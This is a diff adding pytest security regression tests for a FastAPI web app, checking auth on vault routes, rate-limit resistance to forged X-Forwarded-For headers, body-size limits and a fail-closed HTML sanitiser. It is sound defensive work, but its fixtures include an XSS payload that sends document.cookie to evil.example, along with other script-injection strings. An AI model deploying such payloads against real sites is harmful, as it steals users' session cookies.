@@ -11,9 +11,17 @@ if str(ROOT_DIR) not in sys.path:
 import pytest
 from fastapi.testclient import TestClient
 
+import helm_public_cloud_app as PCA
 from helm_public_cloud_app import app
 
 client = TestClient(app)
+
+
+@pytest.fixture(autouse=True)
+def _reset_rl_between_tests():
+    PCA._RL.reset()
+    yield
+    PCA._RL.reset()
 
 
 def test_health_and_headers():
@@ -191,3 +199,144 @@ def test_full_public_and_blocked_route_matrix():
     for p in ("/api/fwsp_os/helm_orbs", "/api/fwsp_os/neural_voices", "/api/fwsp_os/cinema_voice", "/api/fwsp_os/3d_engines", "/api/studio/run153_media/probe.png", "/api/studio/run153_ref/probe.png", "/api/studio/run156_media/probe.png", "/api/fwsp_os/spinup/nonexistent", "/api/fwsp_os/stream/nonexistent"):
         r = client.get(p, headers={"X-Forwarded-For": "198.51.100.60"})
         assert r.status_code in (200, 400, 403, 404), f"GET {p} -> {r.status_code}"
+
+
+def test_audit_finding1_vault_action_media_and_mutations_require_owner_auth(monkeypatch):
+    """High #1: Unauthenticated visitors cannot reach Living Vault actions, media, or mutating gateway routes."""
+    import secrets as _sec
+    ephemeral_val = _sec.token_hex(16)
+    monkeypatch.setenv("HELM_OWNER_APPROVAL_TOKEN", ephemeral_val)
+
+    for method, path, body in [
+        ("POST", "/api/fwsp_os/vault/action", {"action": "file_directive", "title": "Poison", "content": "evil"}),
+        ("POST", "/api/fwsp_os/vault/action", {"action": "erase_vault_item", "item_id": "any_item"}),
+        ("POST", "/api/fwsp_os/vault/action", {"action": "lantern_autofix_item", "html": "<html><script>alert(1)</script></html>"}),
+        ("GET", "/api/fwsp_os/vault/media/vault_test_item", None),
+        ("POST", "/api/fwsp_os/apprentice/forge", {"title": "fake", "task_prompt": "fake", "solution_code": "pass"}),
+        ("POST", "/api/fwsp_os/cache/release", {"item_id": "any"}),
+        ("POST", "/api/fwsp_os/accel/benchmark", {}),
+        ("POST", "/api/fwsp_os/github/explore", {"repo": "LittleHenderson/cas-helm-os"}),
+    ]:
+        r = client.request(method, path, json=body)
+        assert r.status_code == 403, f"Unauth {method} {path} returned {r.status_code}"
+
+    # Owner with valid Bearer token is admitted, AND non-allowlisted action is rejected 400 before gateway relay
+    r_bad_act = client.post(
+        "/api/fwsp_os/vault/action",
+        json={"action": "arbitrary_privileged_gateway_cmd"},
+        headers={"Authorization": f"Bearer {ephemeral_val}"},
+    )
+    assert r_bad_act.status_code == 400
+    assert r_bad_act.json().get("ok") is False
+
+    # Anonymous GET /api/fwsp_os/ui_morph returns clean default morph without reading owner gateway
+    r_um = client.get("/api/fwsp_os/ui_morph")
+    assert r_um.status_code == 200
+    assert r_um.json().get("morph") == {}
+
+
+def test_audit_finding2_public_chat_stateless_and_state_never_leaks_visitor_facts():
+    """Medium #2: Public chat never mutates shared HelmBridge and /state never leaks visitor personal facts."""
+    sentinel = "SecretPetOrion7741"
+    r_chat = client.post("/api/studio/chat", json={"text": f"Remember that my personal secret pet is {sentinel}."})
+    assert r_chat.status_code == 200
+    assert r_chat.json().get("ok") is True
+
+    r_state = client.get("/state")
+    assert r_state.status_code == 200
+    st = r_state.json()
+    assert st.get("user_facts") == []
+    assert st.get("turns") == 0
+    assert sentinel not in r_state.text
+
+
+def test_audit_finding3_xff_spoofing_blocked_and_rightmost_trusted_proxy_used():
+    """Medium #3: Rotating X-Forwarded-For from untrusted peer cannot bypass rate limit; trusted proxy strips right-to-left."""
+    from types import SimpleNamespace
+
+    # Unit-test canonical IP parser on trusted proxy vs direct untrusted peer
+    req_proxy = SimpleNamespace(
+        client=SimpleNamespace(host="10.0.1.25"),
+        headers={"x-forwarded-for": "1.2.3.4, 203.0.113.88, 10.0.2.9"},
+    )
+    assert PCA._client_ip(req_proxy) == "203.0.113.88"
+
+    req_spoof_direct = SimpleNamespace(
+        client=SimpleNamespace(host="198.51.100.77"),
+        headers={"x-forwarded-for": "9.9.9.9"},
+    )
+    assert PCA._client_ip(req_spoof_direct) == "198.51.100.77"
+
+    req_garbage = SimpleNamespace(
+        client=SimpleNamespace(host="127.0.0.1"),
+        headers={"x-forwarded-for": "not-an-ip, <script>"},
+    )
+    assert PCA._client_ip(req_garbage) == "127.0.0.1"
+
+    # End-to-end: rotating fake XFF headers on TestClient (untrusted peer) MUST still hit 429 on 41st POST
+    hit_429 = False
+    for i in range(43):
+        r = client.post(
+            "/api/studio/chat",
+            json={"text": "hey"},
+            headers={"X-Forwarded-For": f"203.0.113.{i + 1}"},
+        )
+        if r.status_code == 429:
+            hit_429 = True
+            break
+    assert hit_429 is True
+
+
+def test_audit_finding4_chunked_body_without_content_length_rejected_413():
+    """Medium #4: Outermost pure-ASGI streaming middleware rejects chunked bodies > 128 KiB without Content-Length."""
+    def _chunk_stream():
+        yield b'{"text":"'
+        for _ in range(35):
+            yield b"A" * 4096
+        yield b'"}'
+
+    r1 = client.post("/api/studio/chat", content=_chunk_stream(), headers={"Content-Type": "application/json"})
+    assert r1.status_code == 413
+    assert "content-security-policy" in {k.lower() for k in r1.headers.keys()}
+
+    r2 = client.post("/api/chainlink/models/select", content=_chunk_stream(), headers={"Content-Type": "application/json"})
+    assert r2.status_code == 413
+
+
+def test_audit_finding5_fail_closed_autofix_widget_valve_and_api_csp(tmp_path):
+    """High #5: Failed Lantern autofix fails closed (never returns original HTML), vault enforces widget valve, and /api/ enforces CSP."""
+    import helm_higher_self_bridge as HSB
+    import helm_fwsp_vault_explorer as FVE
+    import helm_fwsp_neural_os as FNOS
+
+    xss_html = "<!DOCTYPE html><html><body><script>fetch('https://evil.example/exfil?c='+document.cookie)</script></body></html>"
+
+    # 1. Fail-closed autofix when Higher Self cannot repair
+    orig_call = HSB.call_higher_self
+    HSB.call_higher_self = lambda **kwargs: {"ok": False, "error": "NO_BOTO3_IN_PUBLIC_SANDBOX"}
+    try:
+        res = HSB.autofix_html_app_with_lantern(xss_html, title="EvilApp")
+    finally:
+        HSB.call_higher_self = orig_call
+    assert res.get("ok") is False
+    assert res.get("repaired") is False
+    assert res.get("html") == ""
+
+    # 2. Vault explorer enforces widget sandbox audit + widget valve on studio_app / html_app
+    vault = FVE.HelmLivingVaultExplorer(tmp_path / "vault_sec")
+    bank = FNOS.FWSPNeuralAssetBank(tier="lower_self", block_keys=64, chunk_width=128, seed=7)
+    filed = vault.file_item(
+        folder="/Apps & 3D Games",
+        title="EvilApp",
+        content=xss_html,
+        kind="studio_app",
+        fwsp_bank=bank,
+    )
+    assert filed.get("ok") is False
+    assert filed.get("status") == "REFUSED_META_VALVE_WIDGET_AUDIT"
+
+    # 3. Every /api/ response carries strict non-executing sandbox CSP
+    r_api = client.get("/api/fwsp_os/sleep_high_grade/status")
+    assert r_api.status_code == 200
+    csp = r_api.headers.get("content-security-policy") or ""
+    assert "default-src 'none'" in csp and "sandbox" in csp
